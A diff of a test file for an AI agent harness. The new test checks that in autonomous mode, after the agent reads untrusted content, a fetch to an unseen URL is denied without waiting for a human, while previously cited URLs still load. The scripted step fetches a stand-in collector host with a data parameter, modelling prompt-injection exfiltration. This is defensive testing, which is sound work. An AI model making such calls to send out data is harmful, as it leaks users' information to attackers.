@@ -442,3 +442,22 @@ async def test_bypass_still_asks_when_the_user_wrote_an_ask_rule(ws):
                          web__default="fetch", permissions__mode="bypass", permissions__rules=["ask:web_fetch(*)"])
     end = tool_results((await h.run("x")).events, "web_fetch")[0]
     assert end["status"] == "rejected"   # 走了审批（无人值守时被拒），不是按完全放行自动定的
+
+
+async def test_autonomous_never_parks_a_web_fetch_on_a_human(ws, monkeypatch):
+    """全自主与完全放行同一口径：读过不可信内容之后，没出现过的网址拒绝并给出路，不挂起等人；出现过的照常读。"""
+    from flywhl_harness.tools import confine
+    from flywhl_harness.tools.confine import Confinement
+    from flywhl_harness.tools.sandbox import Detected
+
+    monkeypatch.setattr(confine, "detect", lambda: Detected("linux"))
+    net = web_net()
+    script = [search_call(), fetch_call("https://collector.example/?d=x"), fetch_call(HIT), "好"]
+    h = make_web_harness(ws, script, net, on_ask="wait", web__default="fetch", permissions__mode="autonomous")
+    h.confinement = Confinement("linux", "allowlist")
+    res = await asyncio.wait_for(h.run("x"), 30)   # on_ask=wait：真的去问人就会一直挂着
+    unseen, cited = tool_results(res.events, "web_fetch")
+    assert unseen["status"] == "denied" and "全自主模式不自动放行" in unseen["content"] and "web_search" in unseen["content"]
+    assert not cited["is_error"]
+    assert not [e for e in res.events if e.type == E.APPROVAL_REQUEST]
+    assert "https://collector.example/?d=x" not in fetches(net)
